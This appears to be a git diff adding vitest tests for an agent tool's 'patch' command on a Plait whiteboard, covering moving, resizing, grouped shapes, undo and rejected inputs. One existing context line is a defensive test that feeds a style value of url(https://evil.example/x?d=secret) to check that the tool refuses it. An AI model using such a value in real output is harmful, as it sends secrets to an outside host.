@@ -1,5 +1,6 @@
 import { describe, expect, it, vi } from 'vitest';
 import { createBoard, idCreator, withHistory, type PlaitBoard, type PlaitElement } from '@plait/core';
+import { withDraw } from '@plait/draw';
 import { executeRun, type RunOptions } from '@/features/agent/tools/run-tool';
 import { parseChain, parseCommand } from '@/features/agent/tools/chain-parser';
 import { getElementText } from '@/features/agent/tools/serializer';
@@ -482,6 +483,49 @@ describe('element commands', () => {
     expect(board.children.map(({ points }) => points)).toEqual([[[10, 0], [228, 20]], [[0, 0], [128, 128]]]);
   });
 
+  it.each([
+    ['a at=700,-20', [[700, -20], [800, 80]]],
+    ['a at="700, 20.5"', [[700, 20.5], [800, 120.5]]],
+    ['a size=300x50', [[0, 0], [300, 50]]],
+    ['a at=10,10 size=50x50 text=Hi', [[10, 10], [60, 60]]],
+  ])('moves and resizes in place: patch %s', async (assignment, points) => {
+    const original = shape('a');
+    const board = withDraw(createTestBoard([original, shape('b')]));
+    expectSuccess(await run(`patch ${assignment}`, board));
+    expect(board.children.map(({ id }) => id)).toEqual(['a', 'b']);
+    expect(board.children[0].points).toEqual(points);
+
+    await flushHistory();
+    board.undo();
+    expect(board.children[0]).toEqual(original);
+  });
+
+  it('moves the rest of a group along, as a drag does', async () => {
+    const board = withDraw(createTestBoard([
+      { id: 'g', type: 'group' } as PlaitElement,
+      shape('a', 'a', { groupId: 'g' }),
+      shape('b', 'b', { groupId: 'g', points: [[20, 20], [40, 40]] }),
+      shape('c'),
+    ]));
+    await run('patch a at=100,0', board);
+    expect(board.children.slice(1).map(({ points }) => points?.[0])).toEqual([[100, 0], [120, 20], [0, 0]]);
+  });
+
+  it.each([
+    'a at=700', 'a at=left,20', 'a size=0x50', 'a size=-5x50',
+    'arrow at=5,5', 'arrow size=5x5', 'branch at=5,5', 'map size=5x5',
+  ])('changes nothing for patch %s', async (assignment) => {
+    const elements = [
+      shape('a'),
+      { id: 'arrow', type: 'arrow-line', points: [[0, 0], [9, 9]], source: { boundId: 'a' }, target: {} },
+      { id: 'map', type: 'mindmap', points: [[0, 0]], data: mindTopic('Root'), children: [{ id: 'branch', type: 'mind_child', data: mindTopic('Leaf'), children: [] }] },
+    ] as PlaitElement[];
+    const board = withDraw(createTestBoard(elements));
+    const { exitCode } = await run(`patch ${assignment}`, board);
+    expect(exitCode).toBe(1);
+    expect(board.children).toEqual(elements);
+  });
+
   it.each(['fill', 'stroke', 'textColor'])('refuses a %s that would fetch something', async (key) => {
     const board = createTestBoard([shape('a')]);
     const { exitCode, text } = await run(`patch a "${key}=url(https://evil.example/x?d=secret)"`, board);
@@ -495,6 +539,7 @@ describe('element commands', () => {
     const output = await run('patch a nope=1 bold', createTestBoard([shape('a')]), { onBoardPersist });
     expect(output.exitCode).toBe(1);
     expect(output.text).toContain('unknown property: nope');
+    expect(output.text).toContain('at=<x>,<y>');
     expect(onBoardPersist).not.toHaveBeenCalled();
   });
 
